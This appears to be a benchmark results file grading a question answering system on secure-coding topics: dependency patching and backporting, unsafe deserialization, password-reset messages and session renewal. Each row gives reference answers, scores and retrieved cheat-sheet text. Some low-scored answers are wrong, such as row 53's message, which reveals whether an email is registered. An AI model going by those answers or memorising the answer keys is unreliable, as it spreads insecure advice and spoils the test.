+41,How do I keep a bad version of a package from sneaking into my app?,"Limit dependencies to specific versions that were already verified as legitimate and secure, usually with a lockfile such as npm's package-lock.json.",,"**Step 4:** Distribute the patched artifact so that every build resolves it: publish it to the internal registry or proxy that the build already trusts, instead of committing a locally built file into each project. [Vulnerable_Dependency_Management#case-5-3]",0,"Vulnerable Dependency Management > Case 5
+
+version string is not remediation. **Step 4:** Distribute the patched artifact so that every build resolves it: publish it to the internal registry or proxy that the build already trusts, instead of committing a locally built file into each project. Give it a version identifier that remains traceable to the upstream version it derives from, and record its provenance (source commit, CVE, who produced it) so that the next reader can audit it. Expect detection tools to keep flagging the dependency, because [looking at the version number of a package will not tell you whether a backported fix is present](https://access.redhat.com/security/updates/backporting); suppress the alert per CVE as described in the note of [Case 2](#case-2). **Step 5:** Treat the patch as a standing commitment and not a one-off task. Every new upstream release of the dependency has to be re-patched, and every new CVE affecting it adds another patch to carry. Before deciding to maintain patches in-house, size that recurring work against acquiring maintained backports from a provider whose business is producing them. Drop the backport as soon as the fixed version becomes adoptable: re-test the blocker recorded in step 1 at each dependency review, then go back to [Case 1](#case-1).",y
+42,How do I keep a bad version of a package from sneaking into my app?,"Limit dependencies to specific versions that were already verified as legitimate and secure, usually with a lockfile such as npm's package-lock.json.",,"**Step 1:** Update the version of the dependency in the project on a testing environment. [Vulnerable_Dependency_Management#case-1]
+
+**Step 2:** Prior to running the tests, 2 output paths are possible:
+
+- All tests succeed, and thus the update can be pushed to production.
+- One or several tests failed, several output paths are possible:
+    - Failure is due to change in some function calls (_e.g._ signature, argument, package, etc.). The development team must update their code to fit the new library. Once that is done, re-run the tests.
+    - The fixed version cannot be adopted at all (_e.g._ the fix only ships in a new major version that breaks the application, or the vulnerable version is pinned by a transitive dependency). Apply [Case 5](#case-5), using [Case 2](#case-2) as an interim mitigation.
+    - Technical incompatibility of the released dependency (_e.g._ require a more recent runtime version) which leads to the following actions:
+    1. Raise the issue to the provider.
+    2. Apply [Case 2](#case-2) while waiting for the provider's feedback. [Vulnerable_Dependency_Management#case-1]
+
+**Step 4:** Distribute the patched artifact so that every build resolves it: publish it to the internal registry or proxy that the build already trusts, instead of committing a locally built file into each project. Give it a version identifier that remains traceable to the upstream version it derives from, and record its provenance (source commit, CVE, who produced it) so that the next reader can audit it. [Vulnerable_Dependency_Management#case-5-3]
+
+**Step 5:** Treat the patch as a standing commitment and not a one-off task. Every new upstream release of the dependency has to be re-patched, and every new CVE affecting it adds another patch to carry. Before deciding to maintain patches in-house, size that recurring work against acquiring maintained backports from a provider whose business is producing them. Drop the backport as soon as the fixed version becomes adoptable: re-test the blocker recorded in step 1 at each dependency review, then go back to [Case 1](#case-1). [Vulnerable_Dependency_Management#case-5-3]
+
+Note: Suppressing the alert or changing a version string does not make a fix, it only records one. [Vulnerable_Dependency_Management#case-3-4]",0,"Vulnerable Dependency Management > Case 1
+
+#### Context
+
+Patched version of the component has been released by the provider.
+
+#### Ideal condition of application of the approach
+
+Set of automated unit or integration or functional or security tests exist for the features of the application using the impacted dependency allowing to validate that the feature is operational.
+
+#### Approach
+
+**Step 1:**
+
+Update the version of the dependency in the project on a testing environment.
+
+**Step 2:**
+
+Prior to running the tests, 2 output paths are possible:
+
+- All tests succeed, and thus the update can be pushed to production.
+- One or several tests failed, several output paths are possible:
+    - Failure is due to change in some function calls (_e.g._ signature, argument, package, etc.). The development team must update their code to fit the new library. Once that is done, re-run the tests.
+    - The fixed version cannot be adopted at all (_e.g._ the fix only ships in a new major version that breaks the application, or the vulnerable version is pinned by a transitive dependency). Apply [Case 5](#case-5), using [Case 2](#case-2) as an interim mitigation.
+    - Technical incompatibility of the released dependency (_e.g._ require a more recent runtime version) which leads to the following actions:
+    1. Raise the issue to the provider.
+    2. Apply [Case 2](#case-2) while waiting for the provider's feedback.
+
+-----
+
+Vulnerable Dependency Management > Case 5
+
+version string is not remediation. **Step 4:** Distribute the patched artifact so that every build resolves it: publish it to the internal registry or proxy that the build already trusts, instead of committing a locally built file into each project. Give it a version identifier that remains traceable to the upstream version it derives from, and record its provenance (source commit, CVE, who produced it) so that the next reader can audit it. Expect detection tools to keep flagging the dependency, because [looking at the version number of a package will not tell you whether a backported fix is present](https://access.redhat.com/security/updates/backporting); suppress the alert per CVE as described in the note of [Case 2](#case-2). **Step 5:** Treat the patch as a standing commitment and not a one-off task. Every new upstream release of the dependency has to be re-patched, and every new CVE affecting it adds another patch to carry. Before deciding to maintain patches in-house, size that recurring work against acquiring maintained backports from a provider whose business is producing them. Drop the backport as soon as the fixed version becomes adoptable: re-test the blocker recorded in step 1 at each dependency review, then go back to [Case 1](#case-1).
+
+-----
+
+Vulnerable Dependency Management > Case 3
+
+by the detection tool is suppressed per [CVE](https://en.wikipedia.org/wiki/Common_Vulnerabilities_and_Exposures) only once the two points above hold. Suppressing the alert, or changing a version string so that the tool stops matching it, records a fix but does not make one. Expect the tool to keep flagging the dependency even after a correct patch, because [looking at the version number of a package will not tell you whether the fix is present](https://access.redhat.com/security/updates/backporting). That is a reporting problem to be handled with a scoped suppression, not a reason to change the patch.",y
+43,A library I use has a security hole and its maker says the fix is months away. What should I do until then?,"If the provider gives a workaround, test it and then deploy it. Otherwise, wrap the affected calls if that blocks the exploit, or disable or isolate the affected feature. Treat this as temporary and track the real upgrade.",,"**Step 1:** Confirm that the upgrade is really blocked by attempting it on a testing environment as described in [Case 1](#case-1). [Vulnerable_Dependency_Management#case-5-2]
+
+**Step 2:** Isolate the security-relevant change from the rest of the upstream release. Fix commits are frequently bundled with refactoring, renaming and unrelated bugfixes that must not be carried over, and the fix may rely on internal functions that do not exist in the older line, in which case the same check has to be re-implemented instead of cherry-picked. Keep the patch minimal: the goal is to block the vulnerability without changing any existing legitimate behavior. [Vulnerable_Dependency_Management#case-5-2]
+
+**Step 3:** Verify the patch rather than assume it. A test reproducing the vulnerability must fail against the unpatched dependency and pass against the patched one, and both the dependency's own test suite and the application tests must still pass. Silencing the scanner or bumping a version string is not remediation. [Vulnerable_Dependency_Management#case-5-2]
+
+**Step 4:** Distribute the patched artifact so that every build resolves it: publish it to the internal registry or proxy that the build already trusts, instead of committing a locally built file into each project. [Vulnerable_Dependency_Management#case-5-2]
+
+This is called _backporting_, and operating system vendors have handled the same problem this way for years. [Debian](https://www.debian.org/security/faq) states that ""instead of upgrading to a new release we backport security fixes to the version that was shipped in the stable release"", and [Red Hat](https://access.redhat.com/security/updates/backporting) defines backporting as ""the action of taking a fix for a security flaw out of the most recent version of an upstream software package and applying that fix to an older version"". [Vulnerable_Dependency_Management#case-5-1]",2,"Vulnerable Dependency Management > Case 5
+
+in use is available, and automated tests exist for the application features using the dependency. #### Approach **Step 1:** Confirm that the upgrade is really blocked by attempting it on a testing environment as described in [Case 1](#case-1). Backporting is cheaper than a major upgrade in the short term and more expensive over the life of the project, so it must be a deliberate choice rather than the first reflex. Record the exact blocker (breaking API, transitive pin, unsupported runtime), because that is the condition to re-test later. **Step 2:** Isolate the security-relevant change from the rest of the upstream release. Fix commits are frequently bundled with refactoring, renaming and unrelated bugfixes that must not be carried over, and the fix may rely on internal functions that do not exist in the older line, in which case the same check has to be re-implemented instead of cherry-picked. Keep the patch minimal: the goal is to block the vulnerability without changing any existing legitimate behavior. **Step 3:** Verify the patch rather than assume it. A test reproducing the vulnerability must fail against the unpatched dependency and pass against the patched one, and both the dependency's own test suite and the application tests must still pass. Silencing the scanner or bumping a version string is not remediation. **Step 4:** Distribute the patched artifact so that every build resolves it: publish it to the internal registry or proxy that the build already trusts, instead of committing a locally built file into each project.
+
+-----
+
+Vulnerable Dependency Management > Case 5
+
+#### Context A fixed version has been released by the provider, but the project cannot adopt it: - The fix only ships in a new major version that breaks the application code. - The vulnerable version is pinned by a [transitive dependency](https://en.wikipedia.org/wiki/Transitive_dependency) that has not been updated yet. - The version line in use is no longer maintained and the fix landed only on a newer line. This is not [Case 3](#case-3): the fix exists and is public, so nothing has to be invented, but it has to be moved onto the version line that the project can actually run. That practice is called _backporting_, and operating system vendors have handled the same problem this way for years. [Debian](https://www.debian.org/security/faq) states that ""instead of upgrading to a new release we backport security fixes to the version that was shipped in the stable release"", and [Red Hat](https://access.redhat.com/security/updates/backporting) defines backporting as ""the action of taking a fix for a security flaw out of the most recent version of an upstream software package and applying that fix to an older version"". #### Ideal condition of application of the approach The upstream fix can be identified (a commit, a patch file, or an advisory precise enough to locate the change), the source of the version in use is available, and automated tests exist for the application features using the dependency. #### Approach **Step 1:** Confirm that the upgrade is really blocked by attempting it on a testing environment as described in [Case 1](#case-1). Backporting is",y
+44,A library I use has a security hole and its maker says the fix is months away. What should I do until then?,"If the provider gives a workaround, test it and then deploy it. Otherwise, wrap the affected calls if that blocks the exploit, or disable or isolate the affected feature. Treat this as temporary and track the real upgrade.",,"If a provider informs the team that it will take a while to fix the issue and a patched version will not be available before months, the ideal condition of application of the approach is that the provider can share any of the following with the development team: 
+
+- The exploitation code.
+- The list of impacted functions by the vulnerability.
+- A workaround to prevent the exploitation of the issue. [Vulnerable_Dependency_Management#case-2-1]
+
+If a workaround is provided, it should be applied and validated on the testing environment, and thereafter deployed to production. Identify the reachable calls to affected functions and the conditions required to exploit the vulnerability. Use a wrapper only when its checks block those conditions on every affected call path. Otherwise, disable the affected functionality or isolate it while pursuing a fix. [Vulnerable_Dependency_Management#case-2-1]",2,"Vulnerable Dependency Management > Case 2
+
+#### Context Provider informs the team that it will take a while to fix the issue and, so, a patched version will not be available before months. #### Ideal condition of application of the approach Provider can share any of the below with the development team: - The exploitation code. - The list of impacted functions by the vulnerability. - A workaround to prevent the exploitation of the issue. #### Approach **Step 1:** If a workaround is provided, it should be applied and validated on the testing environment, and thereafter deployed to production. Identify the reachable calls to affected functions and the conditions required to exploit the vulnerability. Use a wrapper only when its checks block those conditions on every affected call path. Otherwise, disable the affected functionality or isolate it while pursuing a fix. Treat the wrapper as a temporary mitigation, and track the upgrade or replacement that removes the vulnerable dependency. Moreover, security devices, such as the Web Application Firewall (WAF), can handle such issues by protecting the internal applications through parameter validation and by generating detection rules for those specific libraries. Yet, in this cheat sheet, the focus is set on the application level in order to patch the vulnerability as close as possible to the source. _Illustrative allowlist wrapper: use this only if analysis of the specific vulnerability establishes that the accepted values cannot trigger it. This pattern is not a general defense against remote code execution._ ```java public void callFunctionWithRCEIssue(String externalInput){ //Apply input validation on",y
+45,A library I use has a security hole and its maker says the fix is months away. What should I do until then?,"If the provider gives a workaround, test it and then deploy it. Otherwise, wrap the affected calls if that blocks the exploit, or disable or isolate the affected feature. Treat this as temporary and track the real upgrade.",,"Apply a temporary patch or workaround to mitigate the vulnerability, and consider using a different library or alternative solution if possible.",2,(no valid citation),n
+46,Is it safe to use Python's pickle to load a file that a user uploaded?,"No. Unpickling can execute arbitrary code, so never unpickle untrusted data.",,"No, it is not safe to use Python's pickle to load a file that a user uploaded. According to the Clear-box Review section, ""Unpickling can execute arbitrary code; never unpickle untrusted data."" [Source: Clear-box Review, 1. Uses of `pickle.load()` or `pickle.loads()`]
+
+Therefore, the answer is:
+
+No, it is not safe to use Python's pickle to load a file that a user uploaded. [Source: Clear-box Review, 1. Uses of `pickle.load()` or `pickle.loads()`]",2,(no valid citation),n
+47,Is it safe to use Python's pickle to load a file that a user uploaded?,"No. Unpickling can execute arbitrary code, so never unpickle untrusted data.",,"No, it is not safe to use Python's pickle to load a file that a user uploaded. According to the Clear-box Review section, ""Unpickling can execute arbitrary code; never unpickle untrusted data."" [1]
+
+Source: [Deserialization#python]",2,"Deserialization > Python
+
+#### Opaque-box Review
+
+If the traffic data contains the symbol dot `.` at the end, it's very likely that the data was sent in serialization. It will be only true if the data is not being encoded using Base64 or Hexadecimal schemas. If the data is being encoded, then it's best to check if the serialization is likely happening or not by looking at the starting characters of the parameter value. For example if data is Base64 encoded, then it will most likely start with `gASV`.
+
+#### Clear-box Review
+
+Review the following APIs for untrusted input:
+
+1. Uses of [`pickle.load()` or `pickle.loads()`](https://docs.python.org/3/library/pickle.html#pickle.loads). Unpickling can execute arbitrary code; never unpickle untrusted data. `pickle.loads()` expects bytes-like input, not a Python 3 string.
+
+2. Uses of [PyYAML's unsafe loaders](https://github.com/yaml/pyyaml/blob/6.0.3/lib/yaml/__init__.py#L74-L156), such as `yaml.unsafe_load()` or `yaml.load()` with `Loader=yaml.Loader` or `Loader=yaml.UnsafeLoader`. For untrusted YAML, use [`yaml.safe_load()`](https://pyyaml.org/wiki/PyYAMLDocumentation#the-yaml-package), and do not register custom constructors that allow arbitrary object creation. Current PyYAML requires an explicit `Loader` argument for `yaml.load()`.
+
+3. Uses of [`jsonpickle.decode()`](https://jsonpickle.readthedocs.io/en/latest/api.html#jsonpickle.decode) with untrusted input.",y
+48,Is it safe to use Python's pickle to load a file that a user uploaded?,"No. Unpickling can execute arbitrary code, so never unpickle untrusted data.",,"No, it's not safe. Pickle can execute arbitrary code, making it vulnerable to code injection attacks. Use a safer serialization format like JSON or MessagePack instead.",2,(no valid citation),n
+49,What is a safer way to send objects between my apps than my programming language's built-in method?,Use a pure data format such as JSON or XML. That lowers the chance of the loading logic being turned to malicious use.,,"Using a serialization library that is designed to prevent common serialization vulnerabilities, such as deserialization attacks, is a safer way to send objects between apps.",1,(no valid citation),n
+50,What is a safer way to send objects between my apps than my programming language's built-in method?,Use a pure data format such as JSON or XML. That lowers the chance of the loading logic being turned to malicious use.,,"According to the source [Deserialization#java-2], a safer way to send objects between your apps than your programming language's built-in method is to declare sensitive information variables as `private transient`. For example, the class `myAccount` can have variables 'profit' and 'margin' declared as transient to prevent them from being serialized.
+
+[Deserialization#java-2]",1,"Deserialization > Java
+
+that defined as Serializable, the sensitive information variable should be declared as `private transient`. For example, the class `myAccount`, the variables 'profit' and 'margin' were declared as transient to prevent them from being serialized. ```java public class myAccount implements Serializable { private transient double profit; // declared transient private transient double margin; // declared transient .... ``` #### Prevent Deserialization of Domain Objects Some of your application objects may be forced to implement `Serializable` due to their hierarchy. To guarantee that your application objects can't be deserialized, a `readObject()` method should be declared (with a `final` modifier) which always throws an exception: ```java private final void readObject(ObjectInputStream in) throws java.io.IOException { throw new java.io.IOException(""Cannot be deserialized""); } ``` #### Harden Your Own java.io.ObjectInputStream The `java.io.ObjectInputStream` class is used to deserialize objects. A custom class-resolution allowlist may be useful if: - you can change the code that does the deserialization; - you know what classes you expect to deserialize. The general idea is to override `ObjectInputStream.resolveClass()` to restrict ordinary class resolution during deserialization. This does not check every object: the [serialization specification](https://docs.oracle.com/en/java/javase/17/docs/specs/serialization/input.html#the-objectinputstream-class) handles strings separately and resolves dynamic proxy class descriptors through `resolveProxyClass()`. The following example allows only `Bicycle` through `resolveClass()`. It is an illustrative class check, not a complete deserialization defense: ```java public class LookAheadObjectInputStream extends ObjectInputStream { public LookAheadObjectInputStream(InputStream inputStream) throws IOException { super(inputStream); } /** * Restrict ordinary class resolution to our expected Bicycle class */ @Override protected Class<?> resolveClass(ObjectStreamClass desc) throws IOException, ClassNotFoundException { if (!desc.getName().equals(Bicycle.class.getName())) {",y
+51,What is a safer way to send objects between my apps than my programming language's built-in method?,Use a pure data format such as JSON or XML. That lowers the chance of the loading logic being turned to malicious use.,,"A great reduction of risk is achieved by avoiding native (de)serialization formats. By switching to a pure data format like JSON or XML, you lessen the chance of custom deserialization logic being repurposed towards malicious ends. [Deserialization#using-alternative-data-formats]",2,"Deserialization > Using Alternative Data Formats
+
+A great reduction of risk is achieved by avoiding native (de)serialization formats. By switching to a pure data format like JSON or XML, you lessen the chance of custom deserialization logic being repurposed towards malicious ends.
+
+Many applications rely on a [data-transfer object pattern](https://en.wikipedia.org/wiki/Data_transfer_object) that involves creating a separate domain of objects for the explicit purpose data transfer. Of course, it's still possible that the application will make security mistakes after a pure data object is parsed.",y
+52,"If someone asks to reset a password for an email that isn't registered, what should my site tell them?","The same message it shows for a registered email, returned in a consistent amount of time, so attackers can't work out which accounts exist.",,"If someone asks to reset a password for an email that isn't registered, your site should tell them: ""If that email address is in our database, we will send you an email to reset your password."" [Authentication#authentication-and-error-messages-3]",2,"Authentication > Authentication and Error Messages
+
+for critical applications, the team can decide that under the failure scenario, a user will always be redirected to the support page and a *generic error message* will be returned. Regarding the user enumeration itself, protection against [brute-force attacks](#protect-against-automated-attacks) is also effective because it prevents an attacker from applying the enumeration at scale. Usage of [CAPTCHA](https://en.wikipedia.org/wiki/CAPTCHA) can be applied to a feature for which a *generic error message* cannot be returned because the *user experience* must be preserved. ##### Incorrect and correct response examples ###### Login Incorrect response examples: - ""Login for User foo: invalid password."" - ""Login failed, invalid user ID."" - ""Login failed; account disabled."" - ""Login failed; this user is not active."" Correct response example: - ""Login failed; Invalid user ID or password."" ###### Password recovery Incorrect response examples: - ""We just sent you a password reset link."" - ""This email address doesn't exist in our database."" Correct response example: - ""If that email address is in our database, we will send you an email to reset your password."" ###### Account creation Incorrect response examples: - ""This user ID is already in use."" - ""Welcome! You have signed up successfully."" Correct response example: - ""A link to activate your account has been emailed to the address provided."" ##### Error Codes and URLs The application may return a different [HTTP Error code](https://developer.mozilla.org/en-US/docs/Web/HTTP/Status) depending on the authentication attempt response. It may respond with a 200 for a positive result and a 403 for a negative result. Even though a",y
+53,"If someone asks to reset a password for an email that isn't registered, what should my site tell them?","The same message it shows for a registered email, returned in a consistent amount of time, so attackers can't work out which accounts exist.",,"""Email not found. Please check the email address and try again. If you're sure the email is correct, it's possible that the account has been deleted or is no longer active."" 
+
+This response does not reveal whether the email is registered or not, and it doesn't provide any sensitive information.",0,(no valid citation),n
+54,"If someone asks to reset a password for an email that isn't registered, what should my site tell them?","The same message it shows for a registered email, returned in a consistent amount of time, so attackers can't work out which accounts exist.",,Return a consistent message for both existent and non-existent accounts. [Forgot_Password#forgot-password-request],2,"Forgot Password > Forgot Password Request
+
+The password reset process can be broken into two main steps, detailed in the following sections.
+
+When a user uses the forgot password service and inputs their username or email, the below should be followed to implement a secure process:
+
+- Return a consistent message for both existent and non-existent accounts.
+- Ensure that responses return in a consistent amount of time to prevent an attacker enumerating which accounts exist. This could be achieved by using asynchronous calls or by making sure that the same logic is followed, instead of using a quick exit method.
+- Implement protections against excessive automated submissions such as rate-limiting on a per-account basis, requiring a CAPTCHA, or other controls. Otherwise an attacker could make thousands of password reset requests per hour for a given account, flooding the user's intake system (e.g., email inbox or SMS) with useless requests.
+- Employ normal security measures, such as [SQL Injection Prevention methods](SQL_Injection_Prevention_Cheat_Sheet.md) and [Input Validation](Input_Validation_Cheat_Sheet.md).",y
+55,Should my site give someone a new session after they log in?,"Yes. The session ID must be regenerated when the user's privilege level changes, such as at login, and the old one destroyed. This prevents session fixation, where an attacker sets the victim's session ID ahead of time.",,"Yes, your site should give someone a new session after they log in. [Session_Management#renew-the-session-id-after-any-privilege-level-change-1]",2,"Session Management > Renew the Session ID After Any Privilege Level Change
+
+The session ID must be renewed or regenerated by the web application after any privilege level change within the associated user session. The most common scenario where the session ID regeneration is mandatory is during the authentication process, as the privilege level of the user changes from the unauthenticated (or anonymous) state to the authenticated state though in some cases still not yet the authorized state. Common scenarios to consider include; password changes, permission changes, or switching from a regular user role to an administrator role within the web application. For all sensitive pages of the web application, any previous session IDs must be ignored, only the current session ID must be assigned to every new request received for the protected resource, and the old or previous session ID must be destroyed. The most common web development frameworks provide session functions and methods to renew the session ID, such as `request.getSession(true)` & `HttpSession.invalidate()` (J2EE), `Session.Abandon()` & `Response.Cookies.Add(new...)` (ASP .NET), or `session_start()` & `session_regenerate_id(true)` (PHP). The session ID regeneration is mandatory to prevent [session fixation attacks](https://www.acrossecurity.com/papers/session_fixation.pdf), where an attacker sets the session ID on the victim user's web browser instead of gathering the victim's session ID, as in most of the other session-based attacks, and independently of using HTTP or HTTPS. This protection mitigates the impact of other web-based vulnerabilities that can also be used to launch session fixation attacks, such as HTTP response splitting or XSS (see [here](https://media.blackhat.com/bh-eu-11/Raul_Siles/BlackHat_EU_2011_Siles_SAP_Session-Slides.pdf) and [here](https://media.blackhat.com/bh-eu-11/Raul_Siles/BlackHat_EU_2011_Siles_SAP_Session-WP.pdf)). A complementary recommendation is to use a different session ID",y
+56,Should my site give someone a new session after they log in?,"Yes. The session ID must be regenerated when the user's privilege level changes, such as at login, and the old one destroyed. This prevents session fixation, where an attacker sets the victim's session ID ahead of time.",,"Yes, to prevent session fixation attacks.",2,(no valid citation),n
+57,Should my site give someone a new session after they log in?,"Yes. The session ID must be regenerated when the user's privilege level changes, such as at login, and the old one destroyed. This prevents session fixation, where an attacker sets the victim's session ID ahead of time.",,"Yes, it is recommended to give someone a new session after they log in, as stated in [Session_Management#initial-login-timeout]: ""This extra protection mechanism tries to force the renewal of the session ID pre-authentication, avoiding scenarios where a previously used (or manually set) session ID is reused by the next victim using the same computer, for example, in session fixation attacks.""",2,"Session Management > Initial Login Timeout
+
+Web applications can use JavaScript code in the login page to evaluate and measure the amount of time since the page was loaded and a session ID was granted. If a login attempt is tried after a specific amount of time, the client code can notify the user that the maximum amount of time to log in has passed and reload the login page, hence retrieving a new session ID.
+
+This extra protection mechanism tries to force the renewal of the session ID pre-authentication, avoiding scenarios where a previously used (or manually set) session ID is reused by the next victim using the same computer, for example, in session fixation attacks.",y
